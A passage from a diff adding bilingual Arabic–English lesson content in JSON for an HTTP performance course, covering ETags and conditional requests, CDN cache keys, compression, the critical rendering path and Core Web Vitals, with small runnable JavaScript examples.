+          "Hashed assets: max-age one year + immutable; HTML: no-cache + ETag",
+          "Age = Age header + time since stored"
+        ]
+      },
+      "related": [
+        "http-l26"
+      ]
+    },
+    {
+      "id": "http-c24",
+      "part": "perf",
+      "level": "intermediate",
+      "title": {
+        "ar": "الـ ETag والـ conditional requests",
+        "en": "ETags and conditional requests"
+      },
+      "intro": {
+        "ar": "لما الـ cache يبقى stale مش لازم ننزّل الـ body تاني. نسأل السيرفر \"اتغير؟\" ولو لأ يرد بـ `304` فاضي.",
+        "en": "When a cached copy goes stale we do not need to download the body again. We ask \"has it changed?\" and get an empty `304` if not."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "ETag و If-None-Match",
+            "en": "ETag and If-None-Match"
+          },
+          "body": {
+            "ar": [
+              "السيرفر يبعت `ETag: \"v42\"` (بصمة للنسخة — hash للـ content أو version number). المرة الجاية الـ browser يبعت `If-None-Match: \"v42\"`.",
+              "- لو البصمة زي ما هي → `304 Not Modified` من غير body (بايتات قليلة جداً)، والـ browser يستخدم النسخة اللي عنده ويجدد عمرها.",
+              "- لو اتغيرت → `200` بالـ body الجديد و ETag جديد.",
+              "الأقدم: `Last-Modified` + `If-Modified-Since` (دقته ثانية بس). الـ ETag أدق ولو الاتنين موجودين الـ ETag هو اللي بيكسب."
+            ],
+            "en": [
+              "The server sends `ETag: \"v42\"` (a fingerprint of the version — a content hash or version number). Next time the browser sends `If-None-Match: \"v42\"`.",
+              "- Same fingerprint → `304 Not Modified` with no body (very few bytes); the browser reuses its copy and refreshes its age.",
+              "- Changed → `200` with the new body and a new ETag.",
+              "The older mechanism: `Last-Modified` + `If-Modified-Since` (one-second precision). ETags are more precise and win when both are present."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "const enc = new TextEncoder();\nasync function etagOf(body) {\n  const digest = await crypto.subtle.digest('SHA-1', enc.encode(body));\n  return '\"' + [...new Uint8Array(digest)].slice(0, 8).map(b => b.toString(16).padStart(2, '0')).join('') + '\"';\n}\nfunction matches(ifNoneMatch, etag) {\n  if (!ifNoneMatch) return false;\n  if (ifNoneMatch.trim() === '*') return true;\n  const strip = t => t.trim().replace(/^W\\//, '');            // weak comparison for GET\n  return ifNoneMatch.split(',').some(t => strip(t) === strip(etag));\n}\nlet body = JSON.stringify([{ id: 1, name: 'Mug' }]);\nasync function handle(req) {\n  const etag = await etagOf(body);\n  if (matches(req.headers.get('if-none-match'), etag)) return new Response(null, { status: 304, headers: { ETag: etag } });\n  return new Response(body, { status: 200, headers: { ETag: etag, 'Cache-Control': 'no-cache' } });\n}\nconst first = await handle(new Request('https://api.example.com/products'));\nconst tag = first.headers.get('etag');\nconsole.log(first.status);   // 200\nconst second = await handle(new Request('https://api.example.com/products', { headers: { 'If-None-Match': tag } }));\nconsole.log(second.status);  // 304\nbody = JSON.stringify([{ id: 1, name: 'Mug' }, { id: 2, name: 'Pen' }]);\nconst third = await handle(new Request('https://api.example.com/products', { headers: { 'If-None-Match': tag } }));\nconsole.log(third.status, third.headers.get('etag') !== tag); // 200 true",
+            "try": {
+              "ar": "ابعت If-None-Match فيه W/ قبل الـ tag وشوف إنه لسه 304.",
+              "en": "Send If-None-Match with a W/ prefix and see it still returns 304."
+            }
+          }
+        },
+        {
+          "heading": {
+            "ar": "Strong مقابل weak",
+            "en": "Strong vs weak"
+          },
+          "body": {
+            "ar": [
+              "- **Strong** `\"abc\"`: الـ bytes متطابقة بالظبط. لازم للـ range requests و `If-Match`.",
+              "- **Weak** `W/\"abc\"`: \"مكافئ في المعنى\" حتى لو الـ bytes مختلفة شوية (مثلاً compression مختلف). كفاية للـ `If-None-Match` على GET.",
+              "خلي بالك: لو عندك كذا سيرفر ورا load balancer، الـ ETag لازم يتحسب بنفس الطريقة في كلهم (من الـ content مش من inode الملف)، وإلا كل request هيبقى miss."
+            ],
+            "en": [
+              "- **Strong** `\"abc\"`: byte-for-byte identical. Required for range requests and `If-Match`.",
+              "- **Weak** `W/\"abc\"`: \"semantically equivalent\" even if bytes differ slightly (e.g. different compression). Enough for `If-None-Match` on GET.",
+              "Careful: with several servers behind a load balancer, the ETag must be computed identically on all of them (from content, not file inode), or every request misses."
+            ]
+          }
+        },
+        {
+          "heading": {
+            "ar": "If-Match للكتابة",
+            "en": "If-Match for writes"
+          },
+          "body": {
+            "ar": [
+              "نفس الفكرة بالعكس للـ updates: `If-Match: \"v42\"` على PUT/PATCH/DELETE معناها \"نفّذ بس لو النسخة لسه v42\". لو اتغيرت → `412 Precondition Failed`. ده الـ optimistic locking اللي شفناه في API design.",
+              "وبعض الـ APIs بتطلب `If-Match` إجباري وترجع `428 Precondition Required` لو ناقص."
+            ],
+            "en": [
+              "The same idea reversed for updates: `If-Match: \"v42\"` on PUT/PATCH/DELETE means \"only if it is still v42\". If it changed → `412 Precondition Failed`. This is the optimistic locking from API design.",
+              "Some APIs require `If-Match` and reply `428 Precondition Required` when it is missing."
+            ]
+          },
+          "example": {
+            "lang": "bash",
+            "runnable": false,
+            "code": "$ curl -si https://api.example.com/products -H 'If-None-Match: \"1f3a9c7e2b4d6a80\"'\nHTTP/2 304\netag: \"1f3a9c7e2b4d6a80\"\ncache-control: no-cache"
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "ETag = بصمة النسخة",
+          "If-None-Match → 304 من غير body لو متغيرش",
+          "ETag أدق من Last-Modified",
+          "Weak W/ كفاية للـ GET، strong للـ If-Match والـ ranges",
+          "If-Match + 412 = optimistic locking"
+        ],
+        "en": [
+          "ETag = a fingerprint of the version",
+          "If-None-Match → bodyless 304 when unchanged",
+          "ETags are more precise than Last-Modified",
+          "Weak W/ is enough for GET; strong for If-Match and ranges",
+          "If-Match + 412 = optimistic locking"
+        ]
+      },
+      "related": [
+        "http-l27"
+      ]
+    },
+    {
+      "id": "http-c25",
+      "part": "perf",
+      "level": "advanced",
+      "title": {
+        "ar": "الـ CDN والـ cache keys والـ compression",
+        "en": "CDNs, cache keys and compression"
+      },
+      "intro": {
+        "ar": "الـ CDN بيقرّب المحتوى من اليوزر، والـ compression بيصغّره. الاتنين من أرخص وأقوى تحسينات الأداء — لو اتظبطوا صح.",
+        "en": "A CDN moves content close to users and compression shrinks it. Both are among the cheapest, strongest performance wins — when configured correctly."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "الـ CDN",
+            "en": "The CDN"
+          },
+          "body": {
+            "ar": [
+              "الـ CDN (Cloudflare، CloudFront، Fastly) شبكة **edge servers** في مدن كتير. اليوزر في القاهرة يتخدم من edge قريب بدل السيرفر في أوروبا: RTT أقل، والـ origin عليه ضغط أقل.",
+              "- **Cache hit**: الـ edge عنده نسخة fresh → يرد فوراً. **Miss**: يروح للـ origin ويخزن.",
+              "- **Purge / invalidation**: لما المحتوى يتغير قبل ما الـ TTL يخلص. الأسهل إنك تتجنب الحاجة ليه بالـ hashed filenames، أو تستخدم cache tags.",
+              "- الـ CDNs كمان بتدي TLS termination و HTTP/3 و DDoS protection و WAF."
+            ],
+            "en": [
+              "A CDN (Cloudflare, CloudFront, Fastly) is a network of **edge servers** in many cities. A user in Cairo is served from a nearby edge instead of a server in Europe: lower RTT and less load on the origin.",
+              "- **Cache hit**: the edge has a fresh copy → instant reply. **Miss**: it goes to the origin and stores the result.",
+              "- **Purge / invalidation**: when content changes before its TTL ends. Best avoided with hashed filenames, or use cache tags.",
+              "- CDNs also give TLS termination, HTTP/3, DDoS protection and a WAF."
+            ]
+          }
+        },
+        {
+          "heading": {
+            "ar": "الـ Cache key و Vary",
+            "en": "The cache key and Vary"
+          },
+          "body": {
+            "ar": [
+              "الـ **cache key** هو اللي الـ cache بيحدد بيه \"هل ده نفس الطلب؟\". الافتراضي: الـ method + الـ host + الـ path + الـ query.",
+              "- لو الـ response بيختلف بـ header (لغة، encoding) → `Vary: Accept-Language, Accept-Encoding` بيضيفهم للـ key.",
+              "- `Vary: Cookie` أو `Vary: User-Agent` بيقتلوا الـ hit ratio (كل يوزر نسخة).",
+              "- نظّف الـ key: شيل `utm_source` و `fbclid` ورتّب الـ query params، وإلا نفس الصفحة تتخزن ألف مرة.",
+              "- **Cache poisoning / deception**: لو header مش في الـ key بيأثر على الـ response، أو صفحة شخصية اتخزنت public → كارثة."
+            ],
+            "en": [
+              "The **cache key** is how a cache decides \"is this the same request?\". Default: method + host + path + query.",
+              "- If the response varies by a header (language, encoding) → `Vary: Accept-Language, Accept-Encoding` adds them to the key.",
+              "- `Vary: Cookie` or `Vary: User-Agent` destroys the hit ratio (one copy per user).",
+              "- Normalise the key: drop `utm_source` and `fbclid` and sort query params, or the same page is stored a thousand times.",
+              "- **Cache poisoning / deception**: a header outside the key that changes the response, or a personal page stored as public → disaster."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "const IGNORED = new Set(['utm_source', 'utm_medium', 'utm_campaign', 'fbclid', 'gclid']);\nfunction cacheKey(method, url, headers = {}, vary = []) {\n  const u = new URL(url);\n  const params = [...u.searchParams].filter(([k]) => !IGNORED.has(k)).sort(([a], [b]) => a.localeCompare(b));\n  const query = new URLSearchParams(params).toString();\n  const varyPart = vary.map(h => h.toLowerCase() + '=' + (headers[h.toLowerCase()] || '')).join('&');\n  return [method, u.host, u.pathname + (query ? '?' + query : ''), varyPart].filter(Boolean).join(' ');\n}\nconst a = cacheKey('GET', 'https://shop.example.com/products?page=2&sort=price&utm_source=fb');\nconst b = cacheKey('GET', 'https://shop.example.com/products?sort=price&page=2');\nconsole.log(a);       // GET shop.example.com /products?page=2&sort=price\nconsole.log(a === b); // true  (same cache entry)\nconsole.log(cacheKey('GET', 'https://shop.example.com/', { 'accept-language': 'ar' }, ['Accept-Language']));\n// GET shop.example.com / accept-language=ar",
+            "try": {
+              "ar": "ضيف Accept-Encoding للـ vary وشوف الـ key.",
+              "en": "Add Accept-Encoding to vary and look at the key."
+            }
+          }
+        },
+        {
+          "heading": {
+            "ar": "الـ Compression",
+            "en": "Compression"
+          },
+          "body": {
+            "ar": [
+              "الـ browser يبعت `Accept-Encoding: gzip, deflate, br, zstd`، والسيرفر يختار ويرد بـ `Content-Encoding: br` + `Vary: Accept-Encoding`.",
+              "- **Brotli** (`br`) أصغر من gzip بـ 15–25% للـ text؛ اعمله pre-compress للـ static files وقت الـ build بأعلى level. `zstd` بقى مدعوم في Chrome و Firefox وسريع جداً في الـ dynamic compression.",
+              "- اضغط الـ text بس (HTML, CSS, JS, JSON, SVG). الصور (JPEG/PNG/WebP/AVIF) والـ video والـ zip مضغوطين أصلاً — ضغطهم تاني إهدار CPU.",
+              "- خلي بالك: compression لـ responses فيها secrets + input من اليوزر على HTTPS ممكن يفتح ثغرات زي BREACH."
+            ],
+            "en": [
+              "The browser sends `Accept-Encoding: gzip, deflate, br, zstd`; the server picks one and replies with `Content-Encoding: br` + `Vary: Accept-Encoding`.",
+              "- **Brotli** (`br`) is 15–25% smaller than gzip for text; pre-compress static files at build time at max level. `zstd` is now supported in Chrome and Firefox and is very fast for dynamic compression.",
+              "- Compress text only (HTML, CSS, JS, JSON, SVG). Images (JPEG/PNG/WebP/AVIF), video and zip are already compressed — recompressing wastes CPU.",
+              "- Beware: compressing responses that mix secrets with user input over HTTPS can enable attacks like BREACH."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "// CompressionStream exists in browsers and Node 18+\nasync function gzipSize(text) {\n  const stream = new Blob([text]).stream().pipeThrough(new CompressionStream('gzip'));\n  return (await new Response(stream).arrayBuffer()).byteLength;\n}\nconst json = JSON.stringify(Array.from({ length: 200 }, (_, i) => ({ id: i, name: 'Product ' + i, inStock: i % 3 !== 0 })));\nconst raw = new TextEncoder().encode(json).length;\nconst gz = await gzipSize(json);\nconsole.log(raw > 9000, gz < raw / 4); // true true\nconsole.log('saved ' + Math.round((1 - gz / raw) * 100) + '%');  // saved 88%  (repetitive JSON compresses very well)",
+            "try": {
+              "ar": "جرّب نص عشوائي (crypto.getRandomValues) وشوف الضغط تقريباً صفر.",
+              "en": "Try random bytes (crypto.getRandomValues) and see almost no gain."
+            }
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "الـ CDN = edge قريب: RTT أقل وضغط أقل على الـ origin",
+          "الـ cache key = method + host + path + query (+ Vary)",
+          "نظّف الـ query وتجنب Vary: Cookie",
+          "Brotli/zstd للـ text بس، ومعاه Vary: Accept-Encoding"
+        ],
+        "en": [
+          "A CDN = a nearby edge: lower RTT and less origin load",
+          "Cache key = method + host + path + query (+ Vary)",
+          "Normalise the query and avoid Vary: Cookie",
+          "Brotli/zstd for text only, with Vary: Accept-Encoding"
+        ]
+      },
+      "related": [
+        "http-l28"
+      ]
+    },
+    {
+      "id": "http-c26",
+      "part": "perf",
+      "level": "advanced",
+      "title": {
+        "ar": "الـ Critical rendering path و Core Web Vitals",
+        "en": "Critical rendering path and Core Web Vitals"
+      },
+      "intro": {
+        "ar": "آخر حلقة: إزاي الـ bytes اللي وصلت تتحول لصفحة سريعة، وإزاي Google بتقيس \"سريعة\" دي.",
+        "en": "The last link: how the bytes that arrived become a fast page, and how Google measures \"fast\"."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "الـ Critical rendering path",
+            "en": "The critical rendering path"
+          },
+          "body": {
+            "ar": [
+              "الـ CRP = أقل حاجة لازم تتنزل وتتعمل parse قبل أول رسمة: HTML → (CSS اللي في الـ head) → render. كل resource render-blocking بيأخر اليوزر.",
+              "- CSS: خليه صغير، و inline الـ critical CSS لو محتاج، وحمّل الباقي بعدين.",
+              "- JS: `defer` (ينزل بالتوازي ويشتغل بعد الـ parse بالترتيب) أو `async` (يشتغل أول ما ينزل، من غير ترتيب — للـ analytics). الـ modules `defer` افتراضياً.",
+              "- `<link rel=\"preload\">` للحاجات المهمة اللي الـ browser هيكتشفها متأخر (font، صورة الـ hero في CSS)، و `fetchpriority=\"high\"` لصورة الـ LCP.",
+              "- `103 Early Hints`: السيرفر يقول للـ browser يبدأ preload وهو لسه بيجهز الـ HTML."
+            ],
+            "en": [
+              "The CRP = the minimum that must be downloaded and parsed before the first paint: HTML → (CSS in the head) → render. Every render-blocking resource delays the user.",
+              "- CSS: keep it small, inline critical CSS if needed, load the rest later.",
+              "- JS: `defer` (downloads in parallel, runs after parsing, in order) or `async` (runs as soon as it arrives, unordered — for analytics). Modules are deferred by default.",
+              "- `<link rel=\"preload\">` for important resources discovered late (a font, a hero image in CSS), and `fetchpriority=\"high\"` on the LCP image.",
+              "- `103 Early Hints`: the server tells the browser to start preloading while it is still generating the HTML."
+            ]
+          },
+          "example": {
+            "lang": "bash",
+            "runnable": false,
+            "code": "<head>\n  <link rel=\"preconnect\" href=\"https://cdn.example.com\" crossorigin>\n  <link rel=\"preload\" href=\"/fonts/cairo.woff2\" as=\"font\" type=\"font/woff2\" crossorigin>\n  <link rel=\"stylesheet\" href=\"/assets/app.3f9a2c.css\">\n  <script src=\"/assets/app.9b1e.js\" defer></script>\n  <script src=\"https://analytics.example.com/a.js\" async></script>\n</head>\n<body>\n  <img src=\"/hero.avif\" width=\"1200\" height=\"600\" fetchpriority=\"high\" alt=\"Sale\">\n  <img src=\"/footer.webp\" width=\"400\" height=\"200\" loading=\"lazy\" alt=\"\">\n</body>"
+          }
+        },
+        {
+          "heading": {
+            "ar": "Core Web Vitals",
+            "en": "Core Web Vitals"
+          },
+          "body": {
+            "ar": [
+              "تلات metrics بتقيس تجربة اليوزر الحقيقي (عند الـ 75th percentile):",
+              "- **LCP** (Largest Contentful Paint): إمتى أكبر عنصر (صورة hero أو عنوان) ظهر. كويس ≤ **2.5s**.",
+              "- **INP** (Interaction to Next Paint): بطء الاستجابة لأي click/tap/keypress طول الزيارة. كويس ≤ **200ms**. (استبدل FID في 2024.)",
+              "- **CLS** (Cumulative Layout Shift): قد إيه الصفحة \"بتتنطط\". كويس ≤ **0.1**.",
+              "وفي metrics مساعدة: **TTFB** (سرعة السيرفر/الـ CDN) و **FCP**."
+            ],
+            "en": [
+              "Three metrics measuring real-user experience (at the 75th percentile):",
+              "- **LCP** (Largest Contentful Paint): when the largest element (hero image or heading) appeared. Good ≤ **2.5s**.",
+              "- **INP** (Interaction to Next Paint): responsiveness to every click/tap/keypress during the visit. Good ≤ **200ms**. (Replaced FID in 2024.)",
+              "- **CLS** (Cumulative Layout Shift): how much the page \"jumps\". Good ≤ **0.1**.",
+              "Supporting metrics: **TTFB** (server/CDN speed) and **FCP**."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "const thresholds = { LCP: [2500, 4000], INP: [200, 500], CLS: [0.1, 0.25] };\nfunction rate(metric, value) {\n  const [good, poor] = thresholds[metric];\n  return value <= good ? 'good' : value <= poor ? 'needs improvement' : 'poor';\n}\nfunction p75(values) {\n  const s = [...values].sort((a, b) => a - b);\n  return s[Math.ceil(0.75 * s.length) - 1];\n}\nconst lcpSamples = [1800, 2100, 2300, 2600, 3900, 2200, 1900, 2400];   // ms, from real users\nconsole.log(p75(lcpSamples), rate('LCP', p75(lcpSamples))); // 2400 good\nconsole.log(rate('INP', 350));   // needs improvement\nconsole.log(rate('CLS', 0.31));  // poor",
+            "try": {
+              "ar": "ضيف 3 samples فوق 4000 وشوف الـ p75 بيتغير.",
+              "en": "Add three samples above 4000 and watch p75 change."
+            }
+          },
+          "tip": {
+            "ar": "قيسهم من يوزرز حقيقيين (RUM، مكتبة `web-vitals`، CrUX) مش من Lighthouse على جهازك السريع بس.",
+            "en": "Measure with real users (RUM, the `web-vitals` library, CrUX), not only Lighthouse on your fast machine."
+          }
+        },
+        {
+          "heading": {
+            "ar": "إزاي تحسّن كل واحد",
+            "en": "How to improve each one"
+          },
+          "body": {
+            "ar": [
+              "- **LCP**: TTFB أسرع (CDN، caching، SSR/SSG)، صورة الـ hero بـ `fetchpriority=\"high\"` ومن غير `loading=\"lazy\"`، صور AVIF/WebP بمقاسات `srcset`، قلّل الـ render-blocking CSS/JS.",
+              "- **INP**: قسّم الـ long tasks (> 50ms) — `await scheduler.yield()` أو `setTimeout`، قلّل الـ JS (code splitting)، متعملش شغل تقيل في الـ event handlers، وفي React استخدم `useTransition` للتحديثات غير العاجلة.",
+              "- **CLS**: حط `width`/`height` (أو `aspect-ratio`) للصور والـ iframes، احجز مكان للـ ads والـ embeds، و `font-display: optional` أو fonts بـ `size-adjust`، ومتحطش content فوق الموجود بعد التحميل."
+            ],
+            "en": [
+              "- **LCP**: faster TTFB (CDN, caching, SSR/SSG), hero image with `fetchpriority=\"high\"` and no `loading=\"lazy\"`, AVIF/WebP with `srcset` sizes, less render-blocking CSS/JS.",
+              "- **INP**: break up long tasks (> 50ms) — `await scheduler.yield()` or `setTimeout`, ship less JS (code splitting), keep event handlers light, and in React use `useTransition` for non-urgent updates.",
+              "- **CLS**: set `width`/`height` (or `aspect-ratio`) on images and iframes, reserve space for ads and embeds, use `font-display: optional` or fonts with `size-adjust`, and never insert content above existing content after load."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "// Simulation: one long task vs. chunks that yield to the event loop\nconst yieldToMain = () => new Promise(r => setTimeout(r, 0));\nasync function processAll(items, chunk = 100) {\n  let longest = 0;\n  for (let i = 0; i < items.length; i += chunk) {\n    const start = performance.now();\n    items.slice(i, i + chunk).forEach(x => Math.sqrt(x));    // the work\n    longest = Math.max(longest, performance.now() - start);\n    await yieldToMain();                                      // let clicks be handled\n  }\n  return longest < 50;\n}\nconsole.log(await processAll(Array.from({ length: 1000 }, (_, i) => i))); // true  (no task over 50ms)",
+            "try": {
+              "ar": "خلي الـ chunk = 1000 (task واحدة) وفكّر في تأثيرها على الـ INP لو الشغل تقيل.",
+              "en": "Set chunk = 1000 (one task) and think about its INP impact if the work were heavy."
+            }
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "الـ CRP: قلّل الـ render-blocking — defer للـ JS و CSS صغير",
+          "preload و fetchpriority و Early Hints للحاجات المهمة",
+          "LCP ≤ 2.5s، INP ≤ 200ms، CLS ≤ 0.1 عند الـ p75",
+          "INP: قسّم الـ long tasks؛ CLS: حط أبعاد للصور",
+          "قيس من يوزرز حقيقيين (RUM)"
+        ],
+        "en": [
+          "CRP: reduce render-blocking — defer JS, keep CSS small",
+          "preload, fetchpriority and Early Hints for key resources",
+          "LCP ≤ 2.5s, INP ≤ 200ms, CLS ≤ 0.1 at p75",
+          "INP: break long tasks; CLS: size your images",
+          "Measure with real users (RUM)"
+        ]
+      },
+      "related": [
+        "http-l29",
+        "http-l30"
+      ]
+    }
+  ]
+}
